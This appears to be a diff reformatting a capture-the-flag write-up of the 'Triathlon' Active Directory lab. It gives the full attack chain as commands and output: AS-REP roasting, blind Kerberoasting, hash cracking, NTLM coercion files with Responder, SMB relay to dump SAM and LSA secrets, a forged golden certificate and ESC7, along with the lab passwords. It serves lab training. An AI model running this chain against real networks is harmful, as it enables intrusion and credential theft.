@@ -1,6 +1,46 @@
-# Enumeration
+---
+description: Hard Active Directory challenge lab
+cover: ../.gitbook/assets/triathlon-cover.png
+coverY: 0
+layout:
+  width: default
+  cover:
+    visible: true
+    size: full
+    mask: radial
+  title:
+    visible: true
+  description:
+    visible: true
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: true
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
+  anchors:
+    visible: true
+tags:
+  - active-directory
+  - asrep-roasting
+  - blind-kerberoasting
+  - golden-cerificate
+  - esc-7
+---
 
-## Rustscan
+# Triathlon
+
+{% embed url="https://www.hacksmarter.org/courses/13a55ed5-7562-4ca4-a025-4b2b49009d3c" %}
+
+## Enumeration
+
+### Rustscan
 
 ```
 rustscan -a 10.1.152.69 -- -sCV -oA Nmap/Scan-10.1.152.69
@@ -142,7 +182,7 @@ Host script results:
 |_  start_date: N/A
 ```
 
-- Services : `WMI,SMB,RDP,WINR,HTTP`
+* Services : `WMI,SMB,RDP,WINR,HTTP`
 
 ```
 rustscan -a 10.1.25.137 -- -sCV -Pn -oA Nmap/Scan-10.1.25.137
@@ -344,8 +384,8 @@ Host script results:
 |_    Message signing enabled and required
 ```
 
-- Services : `WMI,LDAP,SMB,RDP,WINRM,Kerberos`
-- Domain : `tri.lab`
+* Services : `WMI,LDAP,SMB,RDP,WINRM,Kerberos`
+* Domain : `tri.lab`
 
 ```
 rustscan -a 10.1.63.79 -- -sCV -Pn -oA Nmap/Scan-10.1.63.79
@@ -467,9 +507,9 @@ Host script results:
 |_clock-skew: mean: -1s, deviation: 0s, median: -2s
 ```
 
-- Services : `WMI,SMB,RDP,WINRM`
+* Services : `WMI,SMB,RDP,WINRM`
 
-## Username Enumeration
+### Username Enumeration
 
 ```
 └─# nxc smb ../machines_ip.txt -u '' -p '' --users
@@ -518,19 +558,17 @@ rpcclient $> exit
 Cannot connect to server.  Error was NT_STATUS_ACCESS_DENIED
 ```
 
-- All my attempts to enumerate users failed!
-- Then i read this in HSM page
+* All my attempts to enumerate users failed!
+* Then i read this in HSM page
 
-![image.png](Triathlon/image.png)
+![Objective/Scope](<../.gitbook/assets/image (26).png>)
 
-[USA Triathlon Announces 2025 U.S. Elite Triathlon National Team](https://www.usatriathlon.org/articles/news/usa-triathlon-announces-2025-u-s-elite-triathlon-national-team)
+{% embed url="https://www.usatriathlon.org/articles/news/usa-triathlon-announces-2025-u-s-elite-triathlon-national-team" %}
 
-![2025 U.S. Elite Triathlon National Team](Triathlon/Screenshot_2026-12-25_at_22-26-27_USA_Triathlon_Announces_2025_U.S._Elite_Triathlon_National_Team_USA_Triathlon.png)
+![2025 U.S. Elite Triathlon National Team](../.gitbook/assets/Screenshot_2026-12-25_at_22-26-27_USA_Triathlon_Announces_2025_U.S._Elite_Triathlon_National_Team_USA_Triathlon.png)
 
-2025 U.S. Elite Triathlon National Team
-
-- This website listed the player names
-- With the player names i made users file to create possible usernames combinations
+* This website listed the player names
+* With the player names i made users file to create possible usernames combinations
 
 ```
 Gwen Jorgensen
@@ -544,20 +582,20 @@ John Reed
 Seth Rider
 ```
 
-- I used `username-anarchy` to get possible usernames
+* I used `username-anarchy` to get possible usernames
 
 ```
 username-anarchy -i ../potential_users.txt > brute_users.txt
 ```
 
-- It created 127 potential users
+* It created 127 potential users
 
 ```
 └─# wc -l brute_users.txt
 127 brute_users.txt
 ```
 
-- I used `impacket-GetNPUsers` to verify usernames
+* I used `impacket-GetNPUsers` to verify usernames
 
 ```
 impacket-GetNPUsers tri.lab/'':'' -dc-ip 10.1.25.137 -usersfile brute_users.txt -format hashcat
@@ -696,8 +734,8 @@ $krb5asrep$23$t.spivey@TRI.LAB:<REDACTED>
 [-] Kerberos SessionError: KDC_ERR_C_PRINCIPAL_UNKNOWN(Client not found in Kerberos database)
 ```
 
-- Out of all users `t.spivey` hash no pre auth enabled so kerbrute gave his `asrep` hash
-- I tried to crack the hash with `rockyou.txt` which got `exhausted`
+* Out of all users `t.spivey` hash no pre auth enabled so kerbrute gave his `asrep` hash
+* I tried to crack the hash with `rockyou.txt` which got `exhausted`
 
 ```
 └─# hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt -O
@@ -771,18 +809,17 @@ Started: Fri Dec 25 21:04:15 2026
 Stopped: Fri Dec 25 21:04:16 2026
 ```
 
-- Then i tried to crack again with `OneRuleToRuleThemAll.rule` which also got `exhausted`
-- rockyou with `OneRuleToRuleThemAll.rule` got `745 billion hashes` still didn’t crack :(
+* Then i tried to crack again with `OneRuleToRuleThemAll.rule` which also got `exhausted`
+* rockyou with `OneRuleToRuleThemAll.rule` got `745 billion hashes` still didn’t crack :(
 
-[https://github.com/NotSoSecure/password_cracking_rules/blob/master/OneRuleToRuleThemAll.rule](https://github.com/NotSoSecure/password_cracking_rules/blob/master/OneRuleToRuleThemAll.rule)
+[https://github.com/NotSoSecure/password\_cracking\_rules/blob/master/OneRuleToRuleThemAll.rule](https://github.com/NotSoSecure/password_cracking_rules/blob/master/OneRuleToRuleThemAll.rule)
 
-- At this point of time i am pretty sure this hash is not meant to be cracked , But i had `rockyou2024` lying in my system which is filtered from original `rockyou2024` , my filtered one has `1.7 billion` passwords which is way less from original’s `9 billion`
-- I tried to crack the hash with that without any `rule` added to `hashcat` , If i add `OneRuleToRuleThemAll.rule` it takes unreasonable amount of time even that didn’t crack
+* At this point of time i am pretty sure this hash is not meant to be cracked , But i had `rockyou2024` lying in my system which is filtered from original `rockyou2024` , my filtered one has `1.7 billion` passwords which is way less from original’s `9 billion`
+* I tried to crack the hash with that without any `rule` added to `hashcat` , If i add `OneRuleToRuleThemAll.rule` it takes unreasonable amount of time even that didn’t crack
 
 > So the hash was not cracked
-> 
 
-# Blind Kerberoasting
+## Blind Kerberoasting
 
 ```
 impacket-GetUserSPNs -no-preauth t.spivey -usersfile brute_users.txt -dc-ip 10.1.25.137 -outputfile hash.krb tri.lab/
@@ -925,7 +962,7 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 $krb5tgs$23$*j.reed$TRI.LAB$j.reed*<REDACTED>
 ```
 
-- I tried to crack this with `hashcat`
+* I tried to crack this with `hashcat`
 
 ```
 hashcat -m 13100 krb.hash /usr/share/wordlists/rockyou.txt -O
@@ -1004,7 +1041,7 @@ Stopped: Fri Dec 25 22:14:32 2026
 
 ```
 
-- I was not able to crack with regular `rockyou` i tried again with rule `OneRuleToRuleThemAll.rule`
+* I was not able to crack with regular `rockyou` i tried again with rule `OneRuleToRuleThemAll.rule`
 
 ```
 hashcat -m 13100 krb.hash /usr/share/wordlists/rockyou.txt -O -r OneRuleToRuleThemAll.rule
@@ -1083,7 +1120,7 @@ Started: Fri Dec 25 22:17:24 2026
 Stopped: Fri Dec 25 22:17:27 2026
 ```
 
-# NTLM Coercion
+## NTLM Coercion
 
 ```
 nxc smb machines_ip.txt -u j.reed -p Utah123 --shares
@@ -1121,8 +1158,8 @@ SMB         10.1.25.137     445    RUN-SRV          SYSVOL          READ        
 Running nxc against 3 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
 ```
 
-- We have a share which have `read/write` permissions on which we can abuse by doing `NTLM Coercion` attack
-- I use `ntlm_theft` to generate all types of files
+* We have a share which have `read/write` permissions on which we can abuse by doing `NTLM Coercion` attack
+* I use `ntlm_theft` to generate all types of files
 
 ```
 ntlm_theft --server <YOUR-IP> -f '@' -g all
@@ -1158,7 +1195,7 @@ Created: @/@.bat (BROWSE TO FOLDER)
 Generation Complete.
 ```
 
-- I used `smbclient` to keep all those generated files from `ntlm_theft` in that share `TransitionZone$`
+* I used `smbclient` to keep all those generated files from `ntlm_theft` in that share `TransitionZone$`
 
 ```
 smbclient '//10.1.63.79/TransitionZone$' -U 'tri.lab/j.reed%Utah123'
@@ -1199,7 +1236,7 @@ putting file @/@.jnlp as \@\@.jnlp (0.2 kB/s) (average 4.4 kB/s)
 smb: \> exit
 ```
 
-- I now ran `reponder`
+* I now ran `reponder`
 
 ```
 responder -I tun0 -dP
@@ -1286,26 +1323,26 @@ responder -I tun0 -dP
 [SMB] NTLMv2-SSP Hash     : e.ackerlund::TRI:0b2a96b19b2a5a71:<REDACTED>
 ```
 
-- I got a `NTLMv2` hash for the user `e.ackerlund`
-- Now i used `hashcat` to crack this hash with `rockyou.txt` which got `exhausted` and reran hashcat with the rule `OneRuleToRuleThemAll.rule` which too didn’t crack
+* I got a `NTLMv2` hash for the user `e.ackerlund`
+* Now i used `hashcat` to crack this hash with `rockyou.txt` which got `exhausted` and reran hashcat with the rule `OneRuleToRuleThemAll.rule` which too didn’t crack
 
-# SMB Relaying
+## SMB Relaying
 
-- Even though till now in our nxc cmd’s nxc showed smb signing is enabled on all 3 machines but that’s not the case
-- SMB signing is diabled on `BIKE-SRV` and `SWIM-SRV`
-- In SMB Relay we can relay the `NTLMv2` hash to other machines which have `SMB Signing disabled` using `impacket-ntlmrelayx` which can dump the `SAM` on the other machine to which the `NTLMv2` hash got relayed to
-- This only works when the `relayed user` is `local admin` on the `relayed machine`
+* Even though till now in our nxc cmd’s nxc showed smb signing is enabled on all 3 machines but that’s not the case
+* SMB signing is diabled on `BIKE-SRV` and `SWIM-SRV`
+* In SMB Relay we can relay the `NTLMv2` hash to other machines which have `SMB Signing disabled` using `impacket-ntlmrelayx` which can dump the `SAM` on the other machine to which the `NTLMv2` hash got relayed to
+* This only works when the `relayed user` is `local admin` on the `relayed machine`
 
 ```
 impacket-ntlmrelayx -t smb://BIKE-SRV -smb2support
 ```
 
-![ntlmrelayx dumping sam](Triathlon/image%201.png)
+![ntlmrelayx dumping sam](<../.gitbook/assets/image 1 (15).png>)
 
 ntlmrelayx dumping sam
 
-- After so many tries by `imapacket-ntlmrelayx` we get the `SAM` with `local administrator hash`
-- Now i run `nxc` with `--lsa`
+* After so many tries by `imapacket-ntlmrelayx` we get the `SAM` with `local administrator hash`
+* Now i run `nxc` with `--lsa`
 
 ```
 nxc smb 10.1.152.69 -u administrator -H <REDACTED> --lsa
@@ -1326,17 +1363,15 @@ SMB         10.1.152.69     445    BIKE-SRV         dpapi_machinekey:<REDACTED>
 SMB         10.1.152.69     445    BIKE-SRV         [+] Dumped 8 LSA secrets to /root/.nxc/logs/lsa/BIKE-SRV_10.1.152.69_2026-12-25_233903.secrets and /root/.nxc/logs/lsa/BIKE-SRV_10.1.152.69_2026-12-25_233903.cached
 ```
 
-- I tried to crack `dcc2` hash for `m.pearson` with hashcat
+* I tried to crack `dcc2` hash for `m.pearson` with hashcat
 
 ```
 hashcat -m 2100 dcc2.hash /usr/share/wordlists/rockyou.txt
 ```
 
-![using hashcat to show password of cracked dcc2 hash ](Triathlon/image%202.png)
+![using hashcat to show password of cracked dcc2 hash](<../.gitbook/assets/image 2 (14).png>)
 
-using hashcat to show password of cracked dcc2 hash 
-
-- I ran `nxc` to validate credentials for `m.pearson`
+* I ran `nxc` to validate credentials for `m.pearson`
 
 ```
  └─# nxc smb machines_ip.txt -u m.pearson -p <REDACTED>
@@ -1361,11 +1396,11 @@ SMB         10.1.63.79      445    SWIM-SRV         [+] Executed command via wmi
 SMB         10.1.63.79      445    SWIM-SRV         tri\m.pearson
 ```
 
-- `m.pearson domain user` is local administrator on `SWIM-SRV`
+* `m.pearson domain user` is local administrator on `SWIM-SRV`
 
-# Golden Certificate (Method - 1)
+## Golden Certificate (Method - 1)
 
-- I ran `certipy-ad` to find any vulnerable templates
+* I ran `certipy-ad` to find any vulnerable templates
 
 ```
 └─# certipy-ad find -u m.pearson -p '2silver' -dc-ip 10.1.25.137 -vuln -stdout
@@ -1419,8 +1454,8 @@ Certificate Templates                   : [!] Could not find any certificate tem
 
 ```
 
-- From the `certipy-ad` output we can see that our `CA` is running on `SWIM-SRV.tri.lab`
-- We know that `m.pearson` is `local administrator` on that system we can do `golden certificate` attack using `certipy-ad ca`
+* From the `certipy-ad` output we can see that our `CA` is running on `SWIM-SRV.tri.lab`
+* We know that `m.pearson` is `local administrator` on that system we can do `golden certificate` attack using `certipy-ad ca`
 
 ```
 certipy-ad ca -u m.pearson -p <REDACTED> -ns 10.1.25.137 -target SWIM-SRV -config 'SWIM-SRV\tri-CA' -backup
@@ -1444,18 +1479,18 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
 ```
 
-- Since we got private key for the ca , we can target a domain administrator
-- Since the default administrator account is disabled
+* Since we got private key for the ca , we can target a domain administrator
+* Since the default administrator account is disabled
 
-![image.png](Triathlon/image%203.png)
+![Bloodhound page for domain administrator](<../.gitbook/assets/image 3 (12).png>)
 
-- we use another domain adminstrator account `j.reed_adm`
+* we use another domain adminstrator account `j.reed_adm`
 
-![Domain Admins](Triathlon/image%204.png)
+![Domain Admins](<../.gitbook/assets/image 4 (10).png>)
 
 Domain Admins
 
-- we can get forged certificate using `certipy-ad forge`
+* we can get forged certificate using `certipy-ad forge`
 
 ```
 certipy-ad forge -ca-pfx tri-CA.pfx -upn j.reed_adm@tri.lab -sid S-1-5-21-542797205-3952052766-1175187200-1109 -crl ldap:///
@@ -1469,7 +1504,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Wrote forged certificate and private key to 'j.reed_adm_forged.pfx'
 ```
 
-- we could use `certipy-ad` auth to get `ntlm` hash for `j.reed_adm` user
+* we could use `certipy-ad` auth to get `ntlm` hash for `j.reed_adm` user
 
 ```
 certipy-ad auth -pfx j.reed_adm_forged.pfx -dc-ip 10.1.25.137
@@ -1492,7 +1527,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Got hash for 'j.reed_adm@tri.lab': <REDACTED>
 ```
 
-# ESC 7 (Method - 2)
+## ESC 7 (Method - 2)
 
 ```
 certipy-ad req -u m.pearson@tri.lab -p <REDACTED> -ca tri-CA -template SubCA -upn j.reed_adm@tri.lab -target SWIM-SRV
@@ -1550,4 +1585,4 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Wrote certificate and private key to 'j.reed_adm.pfx'
 ```
 
-![image.png](Triathlon/image%205.png)
+![](<../.gitbook/assets/image 5 (10).png>)
